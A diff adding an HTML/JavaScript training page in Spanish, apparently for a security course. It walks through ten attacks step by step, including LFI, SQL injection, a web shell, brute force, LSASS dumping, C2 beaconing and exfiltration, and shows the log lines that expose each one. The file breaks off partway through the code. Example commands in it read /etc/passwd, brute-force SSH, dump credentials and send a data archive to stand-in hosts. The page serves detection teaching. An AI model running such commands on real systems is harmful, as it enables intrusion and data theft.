@@ -1,0 +1,662 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>Boceto Academia v3 — cada fase como pantalla real + logs</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    background: #0a1524;
+    color: #d6dde6;
+    font: 14px/1.5 ui-monospace, Consolas, "Cascadia Mono", monospace;
+    margin: 0; padding: 30px 34px 60px;
+  }
+  h1 {
+    font-size: 16px; letter-spacing: .14em; text-transform: uppercase;
+    color: #1fc8ff; margin: 0 0 6px;
+  }
+  .sub { color: #8b97a6; font-size: 12px; margin: 0 0 14px; max-width: 960px; }
+  .sub b { color: #fb8500; font-weight: 700; }
+
+  .legend {
+    display: flex; flex-wrap: wrap; gap: 10px 22px;
+    background: #0d1b2c; border: 1px solid #22405e;
+    padding: 10px 16px; font-size: 12px; margin: 0 0 26px;
+    max-width: 1100px;
+  }
+  .legend span { display: inline-flex; align-items: center; gap: 8px; }
+  .k { color: #eef3f8; }
+  .k.orange { color: #fb8500; }
+  .k.red { color: #ff6b6b; }
+  .k.blue { color: #1fc8ff; }
+  .dotk { width: 11px; height: 11px; border-radius: 50%; display: inline-block; }
+  .tgl { color: #eef3f8; cursor: pointer; user-select: none; }
+  .tgl input { accent-color: #1fc8ff; margin-right: 6px; }
+
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(740px, 1fr));
+    gap: 26px;
+  }
+  .card {
+    background: #0d1b2c;
+    border: 1px solid #22405e;
+    padding: 18px 20px 16px;
+    position: relative;
+  }
+  .card::before {
+    content: ""; position: absolute; top: -1px; left: -1px; width: 14px; height: 14px;
+    background: linear-gradient(135deg, #1fc8ff 50%, transparent 50%);
+    opacity: .8;
+  }
+  .card h2 { font-size: 14.5px; margin: 0 0 3px; color: #eef3f8; letter-spacing: .04em; }
+  .card h2 .n { color: #1fc8ff; margin-right: 8px; }
+  .card .tag { color: #8b97a6; font-size: 11.5px; margin: 0 0 8px; }
+  .card .plain {
+    font-size: 12.5px; color: #cfd8e3; background: #101f33;
+    border-left: 3px solid #1fc8ff; margin: 0 0 12px; padding: 7px 10px;
+  }
+  .card .plain .lblp {
+    color: #1fc8ff; font-weight: 700; font-size: 10.5px;
+    letter-spacing: .14em; margin-right: 8px;
+  }
+  svg.dg { width: 100%; height: auto; display: block; }
+
+  /* ── encabezado del diagrama ── */
+  .dg .lbl  { fill: #4a6b8d; font: 700 9.5px ui-monospace, Consolas, monospace; letter-spacing: .18em; }
+  .dg .cat  { fill: #4a6b8d; font: 700 9.5px ui-monospace, Consolas, monospace; letter-spacing: .18em; text-anchor: end; }
+
+  /* ── cajas de fase (pantallas) ── */
+  .dg .bx   { fill: #0e1e30; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .bx.mal { stroke: #fb8500; stroke-width: 2; animation: glowP 2.2s ease-in-out infinite; }
+  .dg .num  { fill: #0a1524; stroke: #4a6b8d; stroke-width: 1.5; }
+  .dg .num.mal { stroke: #fb8500; fill: #2b1a06; }
+  .dg .nt   { fill: #d6dde6; font: 700 10.5px ui-monospace, Consolas, monospace; text-anchor: middle; }
+  .dg .nt.mal { fill: #ffcf9a; }
+  .dg .ti   { fill: #eef3f8; font: 700 11px ui-monospace, Consolas, monospace; }
+  .dg .scr  { fill: #081423; stroke: #22405e; stroke-width: 1.5; }
+  .dg .sbar { fill: #101f33; }
+  .dg .sapp { fill: #4a6b8d; font: 700 7.5px ui-monospace, Consolas, monospace; letter-spacing: .12em; }
+  .dg .sdot { fill: #2a4a6b; }
+  .dg .srow { font: 400 8px ui-monospace, Consolas, monospace; }
+  .dg .s-p  { fill: #4a6b8d; }
+  .dg .s-c  { fill: #eef3f8; }
+  .dg .s-o  { fill: #8b97a6; }
+  .dg .s-e  { fill: #ff6b6b; }
+  .dg .s-h  { fill: #fb8500; animation: hlP 2.2s ease-in-out infinite; }
+  .dg .cur  { fill: #1fc8ff; animation: blink .9s steps(1) infinite; }
+
+  /* ── flechas + paquetes ── */
+  .dg .ar   { stroke: #4a6b8d; stroke-width: 2; fill: none; marker-end: url(#arw); }
+  .dg .pk   { fill: #1fc8ff; opacity: 0; filter: drop-shadow(0 0 6px rgba(31,200,255,.9));
+              animation: travel 2.7s linear infinite; }
+  .dg .pk.p2 { animation-delay: .45s; }
+  .dg .pk.p3 { animation-delay: .9s; }
+
+  /* ── conectores ── */
+  .dg .con  { stroke: #fb8500; stroke-width: 1.5; stroke-dasharray: 5 4; fill: none; opacity: .75;
+              animation: ants 1.2s linear infinite; }
+  .dg .hack-con { stroke: #1fc8ff; stroke-width: 1.5; stroke-dasharray: 5 4; fill: none; opacity: .7;
+              marker-end: url(#arwb); animation: ants 1.6s linear infinite; }
+
+  /* ── visor de logs (la pista) ── */
+  .dg .pbox { fill: #171208; stroke: #fb8500; stroke-width: 1.5;
+              animation: pistaP 3s ease-in-out infinite; }
+  .dg .pl   { fill: #fb8500; font: 700 9.5px ui-monospace, Consolas, monospace; letter-spacing: .16em; }
+  .dg .pn   { fill: #8b97a6; font: 400 9.5px ui-monospace, Consolas, monospace; }
+  .dg .pfile{ fill: #4a6b8d; font: 700 9px ui-monospace, Consolas, monospace; text-anchor: end; }
+  .dg .lg   { fill: #cfd8e3; font: 400 9.5px ui-monospace, Consolas, monospace; }
+  .dg .lg.hl{ fill: #ffcf9a; }
+  .dg .loghl{ fill: rgba(251,133,0,.14); stroke: rgba(251,133,0,.55); stroke-width: 1;
+              animation: bgP 3s ease-in-out infinite; }
+  .dg .psep { stroke: #22405e; stroke-width: 1; }
+  .dg .lootl{ fill: #ff6b6b; font: 700 9px ui-monospace, Consolas, monospace; letter-spacing: .1em; }
+  .dg .lootv{ fill: #ffc9c9; font: 400 10.5px ui-monospace, Consolas, monospace; }
+  .dg .lootdot{ fill: #ff6b6b; animation: blink 1.1s steps(1) infinite; }
+  .dg .cap  { fill: #6d7f92; font: 400 10.5px ui-monospace, Consolas, monospace; }
+
+  /* ── personaje hacker ── */
+  .dg .hbody { fill: #16283d; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .arm   { fill: none; stroke: #14243a; stroke-width: 11; stroke-linecap: round; }
+  .dg .hood  { fill: #16283d; stroke: #1fc8ff; stroke-width: 1.5; opacity: .95; }
+  .dg .hrim  { fill: none; stroke: #1fc8ff; stroke-width: 1.2; opacity: .3; }
+  .dg .face  { fill: #040c15; }
+  .dg .frim  { fill: none; stroke: #1fc8ff; stroke-width: 1.2; opacity: .5; }
+  .dg .eye   { fill: #1fc8ff; filter: drop-shadow(0 0 4px rgba(31,200,255,.9));
+               animation: eyeF 4s ease-in-out infinite; }
+  .dg .str   { stroke: #8b97a6; stroke-width: 1.5; }
+  .dg .aglet { fill: #8b97a6; }
+  .dg .lscr  { fill: #0b1a2b; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .scr-in{ fill: #071220; }
+  .dg .lbase { fill: #0e1e30; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .key   { fill: #2a4a6b; opacity: .85; }
+  .dg .code  { fill: #1fc8ff; opacity: .85; animation: codeF 2.4s ease-in-out infinite; }
+  .dg .code.c2 { animation-delay: .5s; }
+  .dg .code.c3 { animation-delay: 1s; }
+  .dg .hand  { fill: #b9c4d1; animation: tap .38s ease-in-out infinite alternate; }
+  .dg .hand.h2 { animation-delay: .19s; }
+  .dg .head  { animation: bob 3s ease-in-out infinite; }
+  .dg .mugb  { fill: #16283d; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .mugh  { fill: none; stroke: #2a4a6b; stroke-width: 1.5; }
+  .dg .steam { fill: none; stroke: #4a6b8d; stroke-width: 1.5; stroke-linecap: round;
+               opacity: 0; animation: steam 2.8s ease-in-out infinite; }
+  .dg .steam.s2 { animation-delay: 1.4s; }
+  .dg .hacklbl { fill: #4a6b8d; font: 400 10px ui-monospace, Consolas, monospace; text-anchor: middle; }
+
+  /* ── coreografías por fase ── */
+  .st1 .ty  { animation: typeIn 3s steps(30) infinite; }
+  .st4 .srow{ animation: rowIn 3.2s ease infinite; }
+  .st4 .srow:nth-child(2) { animation-delay: .14s; }
+  .st4 .srow:nth-child(3) { animation-delay: .28s; }
+  .st4 .srow:nth-child(4) { animation-delay: .42s; }
+
+  @keyframes travel {
+    0%   { transform: translateX(0);    opacity: 0; }
+    8%   { opacity: 1; }
+    34%  { transform: translateX(14px); opacity: 1; }
+    42%  { transform: translateX(14px); opacity: 0; }
+    100% { transform: translateX(14px); opacity: 0; }
+  }
+  @keyframes glowP {
+    0, 100% { filter: drop-shadow(0 0 6px rgba(251,133,0,.35)); }
+    50%     { filter: drop-shadow(0 0 15px rgba(251,133,0,.85)); }
+  }
+  @keyframes pistaP {
+    0, 100% { filter: drop-shadow(0 0 6px rgba(251,133,0,.18)); }
+    50%     { filter: drop-shadow(0 0 13px rgba(251,133,0,.42)); }
+  }
+  @keyframes bgP   { 0, 100% { fill: rgba(251,133,0,.10); } 50% { fill: rgba(251,133,0,.24); } }
+  @keyframes hlP   { 0, 100% { opacity: .75; } 50% { opacity: 1; } }
+  @keyframes ants  { to { stroke-dashoffset: -18; } }
+  @keyframes eyeF  { 0, 88%, 100% { opacity: 1; } 93% { opacity: .35; } }
+  @keyframes codeF { 0, 100% { opacity: .25; } 50% { opacity: .9; } }
+  @keyframes tap   { to { transform: translateY(-2.5px); } }
+  @keyframes bob   { 50% { transform: translateY(-2px); } }
+  @keyframes blink { 50% { opacity: .15; } }
+  @keyframes steam {
+    0%   { opacity: 0; transform: translateY(0); }
+    30%  { opacity: .7; }
+    100% { opacity: 0; transform: translateY(-6px); }
+  }
+  @keyframes typeIn {
+    0%   { clip-path: inset(0 100% 0 0); }
+    35%  { clip-path: inset(0 0 0 0); }
+    90%  { clip-path: inset(0 0 0 0); }
+    100% { clip-path: inset(0 100% 0 0); }
+  }
+  @keyframes rowIn {
+    0%   { opacity: 0; transform: translateY(3px); }
+    12%  { opacity: 1; transform: translateY(0); }
+    88%  { opacity: 1; }
+    100% { opacity: 0; }
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    *, *::before, *::after { animation: none !important; }
+    .dg .pk { opacity: 0; }
+  }
+</style>
+</head>
+<body>
+
+<svg width="0" height="0" style="position:absolute">
+  <defs>
+    <marker id="arw" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+      <path d="M0,0 L10,5 L0,10 z" fill="#4a6b8d"/>
+    </marker>
+    <marker id="arwb" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+      <path d="M0,0 L10,5 L0,10 z" fill="#1fc8ff"/>
+    </marker>
+  </defs>
+</svg>
+
+<h1>◆ Academia — bocetos v3: cada fase es una pantalla real</h1>
+<p class="sub">Los 4 pasos ya no son cajitas con texto: cada uno muestra <b>la pantalla donde
+ocurre</b> — la terminal del atacante, la petición HTTP, la query rota, lo que devuelve el
+servidor — y la pista es un <b>visor de logs real</b> con la línea sospechosa resaltada.</p>
+
+<div class="legend">
+  <span><span class="dotk" style="background:#1fc8ff"></span><b class="k blue">①→④</b> 4 pantallas reales, en orden (mirá viajar las bolitas)</span>
+  <span><span class="dotk" style="background:#fb8500"></span><b class="k orange">naranja</b> la fase trampa + la línea resaltada de los logs</span>
+  <span><span class="dotk" style="background:#ff6b6b"></span><b class="k red">rojo</b> lo que gana el atacante (el botín)</span>
+  <span><b class="k">hacker</b> el personaje = quien ejecuta el ataque</span>
+  <span><label class="tgl"><input type="checkbox" id="gifToggle" checked>personaje: <b>GIF animado</b> (desmarcar = SVG vectorial)</label></span>
+</div>
+
+<div class="grid" id="grid"></div>
+
+<script>
+let useGif = true;
+const GIF_SRC = "img/hacker-66aa6782.gif";
+const ATK = [
+  { n:"01", name:"LFI — Local File Inclusion", tag:"Leer archivos del servidor vía la petición", cat:"WEB", mal:1,
+    plain:"El atacante engaña al servidor para que le muestre archivos internos que nunca debió ver.",
+    steps:[
+      { t:"Atacante", app:"TERMINAL", l:[
+        [["p","$ "],["c","curl 'app.test/descarga?"]],
+        ["c","     archivo=../../etc/passwd'"],
+        ["o","→ salta 2 carpetas arriba"],
+        ["o","→ llega a /etc/passwd"]] },
+      { t:"Petición", app:"HTTP REQUEST", l:[
+        ["c","GET /descarga?archivo=../../.."],
+        ["c","     /etc/passwd HTTP/1.1"],
+        ["o","Host: app.test"],
+        ["o","User-Agent: curl/8.5.0"]] },
+      { t:"Servidor", app:"PHP", l:[
+        ["o","path = '/var/www/' + input"],
+        ["o"," → /var/www/../../etc/passwd"],
+        ["h","sin validar '..' ni rutas"],
+        ["o","include(path) abierto"]] },
+      { t:"Archivo servido", app:"RESPUESTA", l:[
+        ["c","HTTP/1.1 200 OK"],
+        ["o","root:x:0:0:root:/root:/bin/sh"],
+        ["o","daemon:x:1:1:daemon:/usr/…"],
+        ["o","(archivo del sistema)"]] }],
+    pista:{ file:"access.log", hl:1, note:"../ en el path + 200 con contenido de /etc/",
+      log:["198.51.100.7  GET /img/logo.png  200  8421",
+           "198.51.100.7  GET /descarga?archivo=../../etc/passwd  200  2048",
+           "198.51.100.7  GET /descarga?archivo=../../etc/shadow  200  1433"] },
+    cap:"Se ve en logs: ../ en los parámetros de la URL · un 200 que devuelve /etc/passwd",
+    loot:"Archivo del sistema abierto" },
+
+  { n:"02", name:"SQL Injection", tag:"Inyectar SQL en una query por input no saneado", cat:"WEB", mal:1,
+    plain:"El atacante mete código de base de datos en un campo de formulario para que la BD le obedezca.",
+    steps:[
+      { t:"Atacante", app:"TERMINAL", l:[
+        ["o","q = \"WHERE id='\" + input"],
+        ["c","input := 1' OR '1'='1"],
+        ["h","la comilla cierra el string"],
+        ["o","la condición siempre cierta"]] },
+      { t:"Petición", app:"HTTP REQUEST", l:[
+        ["c","GET /api/prod?id=1'%20OR%20'1'"],
+        ["c","         ='1 HTTP/1.1"],
+        ["o","Host: app.test"],
+        ["o","Cookie: session=abc123"]] },
+      { t:"Query armada", app:"POSTGRESQL", l:[
+        ["o","SELECT * FROM prod"],
+        ["o"," WHERE id='1' OR '1'='1'"],
+        ["h","WHERE siempre verdadero"],
+        ["o","→ no filtra nada"]] },
+      { t:"Base de datos", app:"RESPUESTA", l:[
+        ["c","HTTP/1.1 200 OK"],
+        ["o","37 filas (esperaba: 1)"],
+        ["o","id=1  nombre=…"],
+        ["o","id=2  nombre=…"]] }],
+    pista:{ file:"access.log", hl:1, note:"comillas en el parámetro + filas de más o error 500",
+      log:["198.51.100.7  GET /api/prod?id=5  200  · 1 fila",
+           "198.51.100.7  GET /api/prod?id=1'%20OR%20'1'='1  200  · 37 filas",
+           "198.51.100.7  GET /api/prod?id=1'  500  · SQLSTATE[42601]"] },
+    cap:"Se ve en logs: comillas y UNION SELECT en parámetros · errores 500 de base de datos",
+    loot:"Todas las filas de la BD" },
+
+  { n:"03", name:"Web Shell", tag:"Un archivo subido que ejecuta comandos a demanda", cat:"WEB", mal:2,
+    plain:"Sube un archivo que parece una imagen, pero en realidad es una terminal remota del servidor.",
+    steps:[
+      { t:"Carga", app:"TERMINAL", l:[
+        ["p","$ "],["c","curl -F file=@img.php \\"],
+        ["c","     app.test/upload"],
+        ["o","HTTP 200 · guardado en"],
+        ["o","/uploads/img.php"]] },
+      { t:"Shell alojada", app:"HTTP REQUEST", l:[
+        ["c","GET /uploads/img.php HTTP/1.1"],
+        ["o","Host: app.test"],
+        ["o","content-type: image/png"],
+        ["h","pero en realidad es PHP"]] },
+      { t:"Comandos", app:"HTTP REQUEST", l:[
+        ["c","POST /uploads/img.php"],
+        ["c","     ?cmd=whoami"],
+        ["o","body vacío · solo parámetros"],
+        ["o","cada POST = una orden"]] },
+      { t:"Control", app:"RESPUESTA", l:[
+        ["c","HTTP/1.1 200 OK"],
+        ["o","www-data"],
+        ["o","(salida cruda de shell)"],
+        ["h","el servidor obedece"]] }],
+    pista:{ file:"access.log", hl:1, note:"POST cortos a un .php con salida de comando, no de imagen",
+      log:["198.51.100.7  GET /uploads/img.php  200  842",
+           "198.51.100.7  POST /uploads/img.php?cmd=cat%20/etc/passwd  200  1842",
+           "198.51.100.7  POST /uploads/img.php?cmd=id  200  37"] },
+    cap:"Se ve en logs: POST cortos a un .php estático · respuestas con salida de comandos",
+    loot:"Control total del servidor" },
+
+  { n:"04", name:"Phishing", tag:"Suplantar una identidad para robar credenciales", cat:"EMAIL", mal:2,
+    plain:"Un correo que finge ser de alguien de confianza para que la víctima escriba su contraseña en un sitio falso.",
+    steps:[
+      { t:"Correo falso", app:"CLIENTE DE MAIL", l:[
+        ["c","De: soporte@micros0ft-"],
+        ["c","    support.test"],
+        ["o","Asunto: tu cuenta expira"],
+        ["o","Link: micros0ft-support.test"]] },
+      { t:"Víctima", app:"NAVEGADOR", l:[
+        ["c","GET /login HTTP/1.1"],
+        ["o","Host: micros0ft-support.test"],
+        ["o","(no es el portal oficial)"],
+        ["o","padlock verde: TLS autofirmado"]] },
+      { t:"Página falsa", app:"FORMULARIO", l:[
+        ["c","POST /login"],
+        ["o","user=juan@empresa.test"],
+        ["o","pass=Hola123!"],
+        ["h","→ en claro, al atacante"]] },
+      { t:"Cuentas", app:"CAJA DEL ATAQUE", l:[
+        ["o","[+] juan@empresa.test"],
+        ["o","    pass = Hola123!"],
+        ["o","redirige a la víctima al real"],
+        ["o","ella no nota nada"]] }],
+    pista:{ file:"proxy.log", hl:1, note:"POST de credenciales a un dominio typosquatting",
+      log:["203.0.113.50  GET /logo.png host=app.test  200",
+           "203.0.113.50  POST /login host=micros0ft-support.test  200  63B",
+           "203.0.113.50  GET /login host=micros0ft-support.test  200"] },
+    cap:"Se ve en logs: clics a dominios nunca vistos · credenciales enviadas a un host que no es el oficial",
+    loot:"La contraseña de la víctima" },
+
+  { n:"05", name:"AiTM — Robo de sesión", tag:"Interceptar el login entre la víctima y el portal real", cat:"IDENTIDAD", mal:3,
+    plain:"Un intermediario finge ser el sitio de login: la víctima le entrega la clave y hasta el código MFA.",
+    steps:[
+      { t:"Proxy atacante", app:"TERMINAL", l:[
+        ["p","$ "],["c","evilproxy -c portal.test"],
+        ["o","copia el login real"],
+        ["o","TLS autofirmado"],
+        ["o","escucha en 203.0.113.50"]] },
+      { t:"Víctima", app:"NAVEGADOR", l:[
+        ["c","GET / HTTP/1.1"],
+        ["o","Host: portal.test"],
+        ["o","pero llega al 203.0.113.50"],
+        ["o","ella cree que es el real"]] },
+      { t:"Portal real", app:"HTTP REQUEST", l:[
+        ["c","POST /signin (reenviado)"],
+        ["o","pass=…  mfa=654321"],
+        ["o","MFA válido → OK"],
+        ["o","aprueba sin sospechar"]] },
+      { t:"Token robado", app:"SESIÓN", l:[
+        ["c","cookie: ESTSSession=eyJhbGci…"],
+        ["h","copiada por el proxy"],
+        ["o","el atacante la reenvió"],
+        ["o","entra él, con MFA ya visto"]] }],
+    pista:{ file:"signin.log", hl:1, note:"login exitoso desde IP nueva + cookie reutilizada",
+      log:["Sign-in ok · IP 198.51.100.44 · MX · MFA",
+           "Sign-in ok · IP 203.0.113.50 · cookie reutilizada",
+           "MFA satisfied 654321 · 00:04 s después"] },
+    cap:"Se ve en logs: login exitoso desde IP nueva · misma cookie reutilizada desde otro lugar",
+    loot:"La sesión ya iniciada" },
+
+  { n:"06", name:"Fuerza bruta", tag:"Probar contraseñas hasta que una entre", cat:"RED", mal:1,
+    plain:"Prueba cientos de contraseñas hasta que una deje pasar al atacante.",
+    steps:[
+      { t:"Atacante", app:"TERMINAL", l:[
+        ["p","$ "],["c","hydra -P lista.txt \\"],
+        ["c","     admin@bastion.test ssh"],
+        ["o","14 contraseñas en cola"],
+        ["o","objetivo: servidor SSH"]] },
+      { t:"Ráfaga", app:"SSH", l:[
+        ["c","attempt 1..13 → admin"],
+        ["e","401 · 401 · 401 …"],
+        ["o","mismo usuario, 40 segundos"],
+        ["h","intento 14: ¿cuál cierra?"]] },
+      { t:"Servidor", app:"AUTH.LOG", l:[
+        ["o","Failed password ×13"],
+        ["o","para user 'admin'"],
+        ["h","luego: Accepted password"],
+        ["o","ventana total: 00:41 s"]] },
+      { t:"Acceso", app:"SESIÓN", l:[
+        ["c","SSH-2.0 abierta"],
+        ["o","desde 203.0.113.77"],
+        ["o","user: admin"],
+        ["o","logro: cuenta válida"]] }],
+    pista:{ file:"auth.log", hl:1, note:"ráfaga de fallos del mismo usuario y un éxito en la misma ventana",
+      log:["Failed password for admin from 203.0.113.77 port 51022",
+           "Failed password ×13 … Accepted password for admin 203.0.113.77",
+           "pam_unix(sshd:session): session opened for user admin"] },
+    cap:"Se ve en logs: ráfaga de fallos de login · un 200 justo después de la ráfaga",
+    loot:"Una cuenta válida" },
+
+  { n:"07", name:"C2 — Beaconing y DNS tunneling", tag:"El malware consulta a su dueño en intervalo regular", cat:"RED", mal:1,
+    plain:"El malware instalado avisa a su dueño cada cierto tiempo, como si fuera un reloj.",
+    steps:[
+      { t:"Malware", app:"TERMINAL", l:[
+        ["p","$ "],["c","beacon --host 198.51.100.90"],
+        ["c","       --interval 60"],
+        ["o","instalado · segundo plano"],
+        ["o","sin ventana ni ícono"]] },
+      { t:"Beacon", app:"HTTP REQUEST", l:[
+        ["c","POST /update HTTP/1.1"],
+        ["o","Host: sync-node.test"],
+        ["o","t=00:00.0 · t=01:00.0 …"],
+        ["h","cada 60.0 s, sin fallar"]] },
+      { t:"Servidor C2", app:"RESPUESTA", l:[
+        ["c","HTTP/1.1 200 OK"],
+        ["o","body: task=enum,upload"],
+        ["o","el dueño manda órdenes"],
+        ["o","la empresa no lo ve"]] },
+      { t:"Carga", app:"TERMINAL", l:[
+        ["p","> "],["c","whoami"],
+        ["o","CORP\\svc_backup"],
+        ["o","luego: sube datos"],
+        ["o","repite en 60 s"]] }],
+    pista:{ file:"proxy.log", hl:1, note:"mismo destino con período constante (jitter 0%)",
+      log:["POST /update 198.51.100.42  200  · 60.0s",
+           "POST /update 198.51.100.42  200  · +60.0s · jitter 0%",
+           "GET /style.css 198.51.100.42  200  · intervalo aleatorio"] },
+    cap:"Se ve en logs: mismo destino con período constante · el tráfico humano nunca es tan parejo",
+    loot:"Órdenes desde el atacante" },
+
+  { n:"08", name:"Exfiltración de datos", tag:"Sacar los datos del perímetro", cat:"RED", mal:2,
+    plain:"Después de robar, los datos se envían hacia afuera en gran volumen.",
+    steps:[
+      { t:"Recolección", app:"TERMINAL", l:[
+        ["p","$ "],["c","find . -name '*.db' | zip"],
+        ["c","     -X dump.zip -"],
+        ["o","482 archivos · 480 MB"],
+        ["o","incluye credenciales.txt"]] },
+      { t:"Empaque", app:"TERMINAL", l:[
+        ["p","$ "],["c","mv dump.zip cumple.jpg"],
+        ["o","renombra para disfrazar"],
+        ["o","extensión: .jpg"],
+        ["h","contenido: base de datos"]] },
+      { t:"Envío", app:"HTTP REQUEST", l:[
+        ["c","PUT /d/1a2b3c HTTP/1.1"],
+        ["o","Host: drop.test"],
+        ["o","Content-Length: 480MB"],
+        ["h","→ 198.51.100.23 (fuera)"]] },
+      { t:"Impacto", app:"RESPUESTA", l:[
+        ["c","HTTP/1.1 201 Created"],
+        ["o","480 MB fuera del perímetro"],
+        ["o","horario: 03:14"],
+        ["h","el atacante ya lo tiene"]] }],
+    pista:{ file:"firewall.log", hl:1, note:"volumen saliente enorme a un destino nuevo, a deshoras",
+      log:["out 443 → app.test  12MB  · tráfico normal",
+           "out 443 → 198.51.100.23  · 480MB  · 03:14",
+           "out 443 → drop.test  · 480MB  · 03:16"] },
+    cap:"Se ve en logs: subida grande a un dominio recién visto · siempre a deshoras",
+    loot:"Los datos robados" },
+
+  { n:"09", name:"MFA fatigue", tag:"Cansar con pushes hasta que aprueben uno", cat:"IDENTIDAD", mal:1,
+    plain:"Con la contraseña en mano, manda avisos MFA sin parar hasta que la víctima aprueba uno por cansancio.",
+    steps:[
+      { t:"Atacante", app:"TERMINAL", l:[
+        ["p","$ "],["c","signin juan@empresa.test"],
+        ["o","contraseña correcta ✓"],
+        ["o","pide segundo factor"],
+        ["o","atacante: ya tiene la clave"]] },
+      { t:"Push ×10", app:"PUSH MFA", l:[
+        ["c","MFA challenge ×10"],
+        ["e","deny · deny · deny …"],
+        ["o","ventana: 4 minutos"],
+        ["h","el móvil no para de vibrar"]] },
+      { t:"Víctima", app:"MÓVIL", l:[
+        ["o","«¿aprobás el acceso?»"],
+        ["o","9 veces: rechazado"],
+        ["h","10ª vez: APROBAR (cansa)"],
+        ["o","00:07 s de duda"]] },
+      { t:"Acceso", app:"SESIÓN", l:[
+        ["c","HTTP 200 · MFA satisfied"],
+        ["o","entra con el push aprobado"],
+        ["o","desde IP del atacante"],
+        ["h","el segundo factor, salteado"]] }],
+    pista:{ file:"mfa.log", hl:1, note:"ráfaga de desafíos MFA + aprobación segundos después de rechazos",
+      log:["MFA denied · juan@empresa.test · 14:02",
+           "MFA approved · juan@empresa.test · 14:06 (tras 9 denegados)",
+           "Sign-in success · IP 203.0.113.91 · 14:06"] },
+    cap:"Se ve en logs: ráfaga de desafíos MFA · aprobación segundos después de varios rechazos",
+    loot:"Acceso con MFA salteado" },
+
+  { n:"10", name:"Robo de credenciales — Volcado de LSASS", tag:"Vuelcar la memoria para robar hashes y seguir lateral", cat:"ENDPOINT", mal:1,
+    plain:"Un programa extrae las contraseñas guardadas en la memoria de Windows.",
+    steps:[
+      { t:"Acceso", app:"TERMINAL", l:[
+        ["p","C:\\> "],["c","procdump.exe -ma 704"],
+        ["o","pid 704 = lsass.exe"],
+        ["o","sin firma digital"],
+        ["o","usuario: SYSTEM"]] },
+      { t:"LSASS", app:"SYSMON 10", l:[
+        ["c","SourceImage: procdump.exe"],
+        ["c","TargetImage: lsass.exe"],
+        ["o","acceso a memoria ajena"],
+        ["h","ACCESS_VM_READ"]] },
+      { t:"Volcado", app:"DISCO", l:[
+        ["o","C:\\Temp\\lsass.dmp"],
+        ["o","68 MB escritos"],
+        ["o","no es un volcado normal"],
+        ["o","apareció en 2 segundos"]] },
+      { t:"Movimiento", app:"TERMINAL", l:[
+        ["o","hashes NTLM extraídos"],
+        ["p","> "],["c","net use \\\\file-02"],
+        ["o","autentica en otra máquina"],
+        ["h","movimiento lateral"]] }],
+    pista:{ file:"sysmon.xml", hl:1, note:"proceso sin firma leyendo la memoria de lsass (Sysmon 10)",
+      log:["Sysmon 10 · svchost.exe → lsass.exe · ok",
+           "Sysmon 10 · procdump.exe → lsass.exe · ACCESS_VM_READ",
+           "Sysmon 11 · file created: C:\\Temp\\lsass.dmp"] },
+    cap:"Se ve en logs: Sysmon 10 — proceso no firmado abre lsass · aparece un .dmp raro",
+    loot:"Hashes para seguir de equipo" },
+];
+
+/* ── helpers de render ── */
+const esc = (s) => String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+
+function box(x, cls) {
+  const y0 = 50, y1 = 216, w = 166, ch = 10;
+  return `<polygon class="bx ${cls || ""}" points="${x+ch},${y0} ${x+w-ch},${y0} ${x+w},${y0+ch} ${x+w},${y1-ch} ${x+w-ch},${y1} ${x+ch},${y1} ${x},${y1-ch} ${x},${y0+ch}"/>`;
+}
+function screen(x, st, idx) {
+  const rows = st.l.slice(0, 6).map((line, i) => {
+    const segs = typeof line[0] === "string" ? [line] : line;
+    let inner = segs.map(([c, t]) => `<tspan class="s-${c}${idx === 0 && c === "c" ? " ty" : ""}">${esc(t)}</tspan>`).join("");
+    if (idx === 0 && i === st.l.length - 1) inner += `<tspan class="cur">▌</tspan>`;
+    return `<text class="srow" x="${x + 16}" y="${121 + i * 13}">${inner}</text>`;
+  }).join("");
+  const dots = [144, 149, 154].map(d => `<circle class="sdot" cx="${x + d}" cy="99" r="2"/>`).join("");
+  return `
+    <rect class="scr" x="${x + 10}" y="92" width="146" height="114" rx="3"/>
+    <rect class="sbar" x="${x + 11}" y="93" width="144" height="14"/>
+    <text class="sapp" x="${x + 16}" y="103">${esc(st.app)}</text>${dots}
+    <g class="st${idx + 1}">${rows}</g>`;
+}
+function phase(x, st, i, mal) {
+  const m = i === mal;
+  return `
+    ${box(x, m ? "mal" : "")}
+    <circle class="num ${m ? "mal" : ""}" cx="${x + 16}" cy="74" r="11"/><text class="nt ${m ? "mal" : ""}" x="${x + 16}" y="78">${i + 1}</text>
+    <text class="ti" x="${x + 34}" y="78">${esc(st.t)}</text>
+    ${screen(x, st, i)}`;
+}
+function hacker() {
+  if (useGif) {
+    return `
+    <line class="hack-con" x1="100" y1="246" x2="96" y2="218"/>
+    <image href="${GIF_SRC}" x="35" y="248" width="126" height="112"/>
+    <text class="hacklbl" x="100" y="372">el atacante, desde su compu</text>`;
+  }
+  const keys1 = Array.from({ length: 11 }, (_, i) =>
+    `<rect class="key" x="${56 + 8 * i}" y="308.5" width="6" height="2.5" rx="1"/>`).join("");
+  const keys2 = Array.from({ length: 10 }, (_, i) =>
+    `<rect class="key" x="${60 + 8 * i}" y="312.5" width="6" height="2.5" rx="1"/>`).join("");
+  return `
+    <line class="hack-con" x1="100" y1="246" x2="96" y2="218"/>
+    <g transform="translate(0,40)">
+      <path class="hbody" d="M54,310 C56,276 74,266 78,260 L122,260 C126,266 144,276 146,310 Z"/>
+      <g class="head">
+        <path class="hood" d="M68,278 C64,228 80,210 100,210 C120,210 136,228 132,278 Z"/>
+        <path class="hrim" d="M76,266 C73,234 85,220 100,220 C115,220 127,234 124,266"/>
+        <ellipse class="face" cx="100" cy="254" rx="17" ry="14"/>
+        <ellipse class="frim" cx="100" cy="254" rx="18.5" ry="15"/>
+        <polygon class="eye" points="88,250 96,246.5 96,252 88,254.5"/>
+        <polygon class="eye" points="112,246.5 120,250 120,254.5 112,252"/>
+      </g>
